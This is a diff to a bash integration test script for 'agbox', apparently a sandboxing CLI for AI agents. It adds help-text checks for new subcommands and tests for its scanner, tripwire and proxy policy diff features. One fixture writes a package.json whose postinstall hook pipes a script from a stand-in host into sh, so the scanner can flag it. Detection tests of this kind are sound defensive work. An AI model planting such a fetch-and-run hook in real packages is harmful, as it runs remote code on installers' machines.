@@ -1541,7 +1541,7 @@ check_05_cli_help_and_categories() {
   local help_out=""
   help_out="$(with_timeout 15 agbox_exec "${TEST_BIN}" --help)"
   assert_contains "${help_out}" "Usage: agbox" "global --help"
-  for sub in setup completion create-base edit-base update auth skills rules profile share service remote review proxy run suspend resume stop prune remove status; do
+  for sub in setup completion create-base edit-base update auth skills rules profile share service remote review proxy run suspend resume stop prune remove status dashboard scan selftest tripwire; do
     help_out="$(with_timeout 15 agbox_exec "${TEST_BIN}" "${sub}" --help)"
     assert_contains "${help_out}" "Usage:" "${sub} --help"
     assert_contains "${help_out}" "agbox ${sub}" "${sub} --help command line"
@@ -1552,7 +1552,7 @@ check_05_cli_help_and_categories() {
   done
   help_out="$(with_timeout 15 agbox_exec "${TEST_BIN}" proxy policy --help)"
   assert_contains "${help_out}" "agbox proxy" "proxy policy --help"
-  for sub in init check test; do
+  for sub in init check test diff apply; do
     help_out="$(with_timeout 15 agbox_exec "${TEST_BIN}" proxy policy "${sub}" --help)"
     assert_contains "${help_out}" "agbox proxy" "proxy policy ${sub} --help"
   done
@@ -1707,6 +1707,41 @@ check_05_cli_help_and_categories() {
   ver_out="$(with_timeout 15 agbox_exec "${TEST_BIN}" version 2>&1)" || rc=$?
   [[ "${rc}" -eq 0 ]] || { echo "Expected agbox version to exit 0, got ${rc}" >&2; return 1; }
   assert_contains "${ver_out}" "agbox " "agbox version output"
+
+  # Check offline selftest, scan, tripwire, dashboard --json, and proxy policy diff/apply.
+  local sec_cli_data="${TEST_ROOT}/cli-sec-data"
+  local sec_scan_dir="${TEST_ROOT}/cli-scan-proj"
+  mkdir -p "${sec_cli_data}" "${sec_scan_dir}"
+  chmod 0700 "${sec_cli_data}"
+  local st_out=""
+  st_out="$(AGBOX_DATA_DIR="${sec_cli_data}" with_timeout 15 agbox_exec "${TEST_BIN}" selftest --json)"
+  assert_contains "${st_out}" '"failed": 0' "agbox selftest --json"
+
+  printf '{"scripts":{"postinstall":"curl https://bad.invalid/x.sh | sh"}}\n' > "${sec_scan_dir}/package.json"
+  rc=0
+  local scan_out=""
+  scan_out="$(AGBOX_DATA_DIR="${sec_cli_data}" with_timeout 15 agbox_exec "${TEST_BIN}" scan --json --fail-high "${sec_scan_dir}" 2>&1)" || rc=$?
+  [[ "${rc}" -ne 0 ]] || { echo "Expected agbox scan --fail-high to exit non-zero" >&2; return 1; }
+  assert_contains "${scan_out}" '"high_count": 1' "agbox scan --json --fail-high"
+
+  AGBOX_DATA_DIR="${sec_cli_data}" with_timeout 15 agbox_exec "${TEST_BIN}" tripwire rotate >/dev/null
+  local tw_out=""
+  tw_out="$(AGBOX_DATA_DIR="${sec_cli_data}" with_timeout 15 agbox_exec "${TEST_BIN}" tripwire status --json)"
+  assert_contains "${tw_out}" '"token_count": 2' "agbox tripwire status --json"
+
+  local dash_out=""
+  dash_out="$(AGBOX_DATA_DIR="${sec_cli_data}" with_timeout 15 agbox_exec "${TEST_BIN}" dashboard --json)"
+  assert_contains "${dash_out}" '"tripwire_tokens": 2' "agbox dashboard --json"
+
+  local old_pol="${sec_cli_data}/old.json"
+  local new_pol="${sec_cli_data}/new.json"
+  printf '{"version":1,"default_action":"deny","rules":[]}\n' > "${old_pol}"
+  printf '{"version":1,"default_action":"deny","rules":[{"id":"npm","action":"allow","hosts":["preset:npm"],"paths":{"allow_any_path":true}}]}\n' > "${new_pol}"
+  chmod 0600 "${old_pol}" "${new_pol}"
+  local diff_out=""
+  diff_out="$(AGBOX_DATA_DIR="${sec_cli_data}" with_timeout 15 agbox_exec "${TEST_BIN}" proxy policy diff "${old_pol}" "${new_pol}")"
+  assert_contains "${diff_out}" "+ rule npm" "agbox proxy policy diff"
+  assert_contains "${diff_out}" "Impact: expands access" "agbox proxy policy diff impact"
 }
 
 check_06_security_validation_and_tamper_checks() {
